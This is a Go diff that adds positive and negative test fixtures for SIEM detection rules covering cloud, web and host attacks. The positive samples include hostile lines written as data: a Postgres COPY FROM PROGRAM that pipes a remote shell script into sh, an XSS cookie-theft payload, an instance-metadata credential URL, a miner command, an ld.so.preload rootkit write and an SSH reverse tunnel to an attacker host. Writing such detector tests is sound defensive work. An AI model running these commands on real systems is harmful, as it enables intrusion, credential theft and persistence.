@@ -237,6 +237,101 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 		})
 	}
 
+	// 24. JWT signature / alg:none burst (3 within 3m)
+	var jwtPos []model.LogRecord
+	for i := 0; i < 3; i++ {
+		jwtPos = append(jwtPos, model.LogRecord{
+			Seq:       uint64(i + 1),
+			Timestamp: baseTS + int64(i)*sec,
+			Service:   "increo-prod-api",
+			Body:      "JsonWebTokenError: invalid signature on bearer token eyJhbGciOiJub25lIn0",
+			Attrs:     map[string]string{"src_ip": "198.51.100.201"},
+		})
+	}
+
+	// 26. AWS WAFv2 BLOCK burst (10 within 5m)
+	var awsWafPos []model.LogRecord
+	for i := 0; i < 10; i++ {
+		awsWafPos = append(awsWafPos, model.LogRecord{
+			Seq:       uint64(i + 1),
+			Timestamp: baseTS + int64(i)*sec,
+			Service:   "aws-waf",
+			Body:      "AWS WAF BLOCK POST /v1/auth/otp/request (RateLimitOtpRequests)",
+			Attrs: map[string]string{
+				"src_ip":          "198.51.100.212",
+				"aws.waf.action":  "BLOCK",
+				"aws.waf.rule_id": "RateLimitOtpRequests",
+				"http.target":     "/v1/auth/otp/request",
+			},
+		})
+	}
+	var awsWafNeg []model.LogRecord
+	for i := 0; i < 10; i++ {
+		awsWafNeg = append(awsWafNeg, model.LogRecord{
+			Seq:       uint64(i + 1),
+			Timestamp: baseTS + int64(i)*sec,
+			Service:   "aws-waf",
+			Body:      "AWS WAF ALLOW GET /v1/orders",
+			Attrs: map[string]string{
+				"src_ip":          "198.51.100.212",
+				"aws.waf.action":  "ALLOW",
+				"aws.waf.rule_id": "Default_Action",
+			},
+		})
+	}
+
+	// 29. Secrets Manager bulk harvesting (8 within 3m)
+	var secretsPos []model.LogRecord
+	for i := 0; i < 8; i++ {
+		secretsPos = append(secretsPos, model.LogRecord{
+			Seq:       uint64(i + 1),
+			Timestamp: baseTS + int64(i)*sec,
+			Service:   "aws-cloudtrail",
+			Body:      fmt.Sprintf("GetSecretValue prod/secret/%d", i),
+			Attrs: map[string]string{
+				"cloud.event_name": "GetSecretValue",
+				"user.name":        "compromised-ci-runner",
+				"src_ip":           "203.0.113.144",
+			},
+		})
+	}
+
+	// 30. ECS abnormal crashloop (5 within 5m) vs rolling deployment stops
+	var ecsPos []model.LogRecord
+	var ecsNeg []model.LogRecord
+	for i := 0; i < 5; i++ {
+		ecsPos = append(ecsPos, model.LogRecord{
+			Seq:       uint64(i + 1),
+			Timestamp: baseTS + int64(i)*sec,
+			Service:   "increo-prod-api",
+			Body:      "ECS Task State Change STOPPED (EssentialContainerExited)",
+			Attrs:     map[string]string{"ecs.stop_code": "EssentialContainerExited"},
+		})
+		ecsNeg = append(ecsNeg, model.LogRecord{
+			Seq:       uint64(i + 1),
+			Timestamp: baseTS + int64(i)*sec,
+			Service:   "increo-prod-api",
+			Body:      "ECS Task State Change STOPPED (ServiceSchedulerInitiated)",
+			Attrs:     map[string]string{"ecs.stop_code": "ServiceSchedulerInitiated", "activity_name": "ecs_task_stopped"},
+		})
+	}
+
+	// 35. Payment card-testing / refund burst (6 within 5m)
+	var paymentPos []model.LogRecord
+	for i := 0; i < 6; i++ {
+		paymentPos = append(paymentPos, model.LogRecord{
+			Seq:       uint64(i + 1),
+			Timestamp: baseTS + int64(i)*sec,
+			Service:   "increo-prod-api",
+			Body:      "payment_failed card_declined",
+			Attrs: map[string]string{
+				"activity_name":  "payment_failed",
+				"event.category": "payment",
+				"merchant_id":    "merch_9921",
+			},
+		})
+	}
+
 	return []BuiltinRuleFixture{
 		{
 			RuleID:       "siembox-builtin-001-ssh-bruteforce",
@@ -423,6 +518,234 @@ func BuiltinRuleTestFixtures() []BuiltinRuleFixture {
 			RuleID:        "siembox-builtin-020-ddos-5xx-latency-spike",
 			PositiveSpans: ddosSpans,
 			NegativeSpans: ddosSpans[:4],
+		},
+		{
+			RuleID: "siembox-builtin-021-web-xss-ssti-xxe",
+			PositiveSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-xss", SpanID: "sp-xss", Service: "b2b-platform-web",
+				Operation: "GET /search", StatusCode: "OK",
+				Attrs: map[string]string{"http.target": "/search?q=%3Cscript%3Ealert(document.cookie)%3C/script%3E"},
+			}},
+			NegativeSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-xss-ok", SpanID: "sp-xss-ok", Service: "b2b-platform-web",
+				Operation: "GET /search", StatusCode: "OK",
+				Attrs: map[string]string{"http.target": "/search?q=wireless+keyboard"},
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-022-rce-deser-proto-pollution",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Body: `ValidationPipe rejected payload {"__proto__":{"isAdmin":true}}`,
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Body: `POST /v1/merchants/settings 200 OK`,
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-023-nextjs-middleware-ssrf",
+			PositiveSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-next", SpanID: "sp-next", Service: "b2b-platform-web",
+				Operation: "GET /dashboard", StatusCode: "OK",
+				Attrs: map[string]string{"http.request.header.x_middleware_subrequest": "middleware:middleware:middleware"},
+			}},
+			NegativeSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-next-ok", SpanID: "sp-next-ok", Service: "b2b-platform-web",
+				Operation: "GET /_next/image", StatusCode: "OK",
+				Attrs: map[string]string{"http.target": "/_next/image?url=%2Flogo.png&w=256&q=75"},
+			}},
+		},
+		{
+			RuleID:       "siembox-builtin-024-jwt-oauth-forgery",
+			PositiveLogs: jwtPos,
+			NegativeLogs: jwtPos[:1],
+		},
+		{
+			RuleID: "siembox-builtin-025-graphql-introspection-batch",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Body: `POST /graphql unauthenticated IntrospectionQuery {"query":"query IntrospectionQuery { __schema { types { name } } }"}`,
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Body: `POST /graphql query GetMerchantOrders completed in 14ms`,
+			}},
+		},
+		{
+			RuleID:       "siembox-builtin-026-aws-waf-block-burst",
+			PositiveLogs: awsWafPos,
+			NegativeLogs: awsWafNeg,
+		},
+		{
+			RuleID: "siembox-builtin-027-aws-logging-kms-tamper",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
+				Body:  "ScheduleKeyDeletion kms key arn:aws:kms:eu-west-1:123456789012:key/prod",
+				Attrs: map[string]string{"cloud.event_name": "ScheduleKeyDeletion", "user.name": "rogue-admin"},
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
+				Body:  "ScheduleKeyDeletion denied",
+				Attrs: map[string]string{"cloud.event_name": "ScheduleKeyDeletion", "cloud.error_code": "AccessDeniedException"},
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-028-aws-sg-s3-public-exposure",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
+				Body:  `AuthorizeSecurityGroupIngress sg-0abc1234 port 5432 cidrIp 0.0.0.0/0`,
+				Attrs: map[string]string{"cloud.event_name": "AuthorizeSecurityGroupIngress"},
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
+				Body:  `AuthorizeSecurityGroupIngress sg-0abc1234 port 5432 cidrIp 10.20.0.0/16`,
+				Attrs: map[string]string{"cloud.event_name": "AuthorizeSecurityGroupIngress"},
+			}},
+		},
+		{
+			RuleID:       "siembox-builtin-029-secrets-manager-harvesting",
+			PositiveLogs: secretsPos,
+			NegativeLogs: secretsPos[:2],
+		},
+		{
+			RuleID:       "siembox-builtin-030-ecs-task-crashloop-spike",
+			PositiveLogs: ecsPos,
+			NegativeLogs: ecsNeg,
+		},
+		{
+			RuleID: "siembox-builtin-031-supply-chain-digest-mismatch",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "ci-supply-chain",
+				Body:  "post-deploy ECS task digest mismatch against Cosign verified URI",
+				Attrs: map[string]string{"activity_name": "ecs_image_digest_mismatch"},
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "ci-supply-chain",
+				Body:  "cosign supply chain verify succeeded",
+				Attrs: map[string]string{"activity_name": "ci_supply_chain_verify", "gate_failed": "false"},
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-032-postgres-rce-tamper",
+			PositiveSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-pg", SpanID: "sp-pg", Service: "rds-postgres",
+				Operation: "COPY cmd_exec", StatusCode: "ERROR",
+				Attrs: map[string]string{"db.statement": "COPY cmd_exec FROM PROGRAM 'curl -s http://198.51.100.50/shell.sh | sh'"},
+			}},
+			NegativeSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-pg-ok", SpanID: "sp-pg-ok", Service: "rds-postgres",
+				Operation: "SELECT subscriptions", StatusCode: "OK",
+				Attrs: map[string]string{"db.statement": "SELECT id, status FROM subscriptions WHERE merchant_id = $1"},
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-033-redis-config-lua-flush",
+			PositiveSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-redis", SpanID: "sp-redis", Service: "elasticache-redis",
+				Operation: "CONFIG SET", StatusCode: "OK",
+				Attrs: map[string]string{"db.statement": "CONFIG SET dir /var/spool/cron"},
+			}},
+			NegativeSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-redis-ok", SpanID: "sp-redis-ok", Service: "elasticache-redis",
+				Operation: "REPLICAOF", StatusCode: "OK",
+				Attrs: map[string]string{"db.statement": "REPLICAOF NO ONE"},
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-034-app-admin-role-escalation",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Body: "merchant_member_updated role=ADMIN",
+				Attrs: map[string]string{
+					"activity_name": "merchant_member_updated",
+					"role":          "ADMIN",
+					"previous_role": "VIEWER",
+					"actor_id":      "usr_8821",
+				},
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "b2b-platform-api",
+				Body: "merchant_member_updated role=ADMIN (unchanged)",
+				Attrs: map[string]string{
+					"activity_name": "merchant_member_updated",
+					"role":          "ADMIN",
+					"previous_role": "ADMIN",
+					"actor_id":      "usr_8821",
+				},
+			}},
+		},
+		{
+			RuleID:       "siembox-builtin-035-payment-fraud-burst",
+			PositiveLogs: paymentPos,
+			NegativeLogs: paymentPos[:2],
+		},
+		{
+			RuleID: "siembox-builtin-036-cryptominer-stratum",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "containerd",
+				Body: "/tmp/.cache/xmrig --url=stratum+tcp://pool.supportxmr.com:3333 --donate-level=1",
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "node",
+				Body: "worker thread pool initialized size=4",
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-037-linux-rootkit-ldpreload",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "auditd",
+				Body: "echo /dev/shm/libhide.so >> /etc/ld.so.preload",
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "ldconfig",
+				Body: "/sbin/ldconfig.real refreshed shared library cache",
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-038-imds-cred-theft-sequence",
+			PositiveSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-imds-38", SpanID: "sp-imds-38", Service: "b2b-platform-web",
+				Host: "ecs-web-01", Operation: "GET /proxy", StatusCode: "OK",
+				Attrs: map[string]string{"http.target": "http://169.254.169.254/latest/meta-data/iam/security-credentials/ecsTaskExecutionRole"},
+			}},
+			PositiveLogs: []model.LogRecord{{
+				Seq: 2, Timestamp: baseTS + 20*sec, TraceID: "tr-imds-38", Service: "aws-cloudtrail",
+				Host: "ecs-web-01", Body: "sts:GetCallerIdentity invoked using temporary security credentials ASIAXYZ",
+			}},
+			NegativeSpans: []model.SpanRecord{{
+				Seq: 1, Timestamp: baseTS, TraceID: "tr-imds-neg", SpanID: "sp-imds-neg", Service: "b2b-platform-web",
+				Host: "ecs-web-01", Operation: "GET /api/profile", StatusCode: "OK",
+				Attrs: map[string]string{"http.target": "/api/profile"},
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 2, Timestamp: baseTS + 20*sec, TraceID: "tr-imds-neg", Service: "b2b-platform-web",
+				Host: "ecs-web-01", Body: "profile fetched",
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-039-ransomware-backup-wipe",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
+				Body:  "DeleteDBSnapshot rds:increo-prod-postgres-final",
+				Attrs: map[string]string{"cloud.event_name": "DeleteDBSnapshot", "user.name": "compromised-ops"},
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "aws-cloudtrail",
+				Body:  "CreateDBSnapshot rds:increo-prod-postgres-nightly",
+				Attrs: map[string]string{"cloud.event_name": "CreateDBSnapshot"},
+			}},
+		},
+		{
+			RuleID: "siembox-builtin-040-ssh-tunnel-port-forward",
+			PositiveLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "auditd",
+				Body: "ssh -N -R 0.0.0.0:15432:increo-prod-rds.eu-west-1.rds.amazonaws.com:5432 attacker@198.51.100.99",
+			}},
+			NegativeLogs: []model.LogRecord{{
+				Seq: 1, Timestamp: baseTS, Service: "sshd",
+				Body: "Accepted publickey for ubuntu from 10.0.1.12 port 55100 ssh2",
+			}},
 		},
 	}
 }
